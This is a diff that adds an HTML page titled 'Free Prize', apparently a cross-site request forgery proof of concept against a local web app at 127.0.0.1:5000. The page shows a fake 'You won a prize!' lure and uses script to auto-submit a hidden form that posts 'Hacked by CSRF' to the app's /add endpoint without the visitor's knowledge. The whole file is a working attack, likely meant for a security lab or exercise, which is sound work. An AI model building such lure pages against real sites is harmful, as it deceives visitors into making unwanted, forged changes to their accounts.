@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html>
+<head><title>Free Prize</title></head>
+<body>
+    <h1>You won a prize!</h1>
+    <form id="f" method="POST" action="http://127.0.0.1:5000/add">
+        <input type="hidden" name="description" value="Hacked by CSRF">
+    </form>
+    <script>document.getElementById("f").submit();</script>
+</body>
+</html>
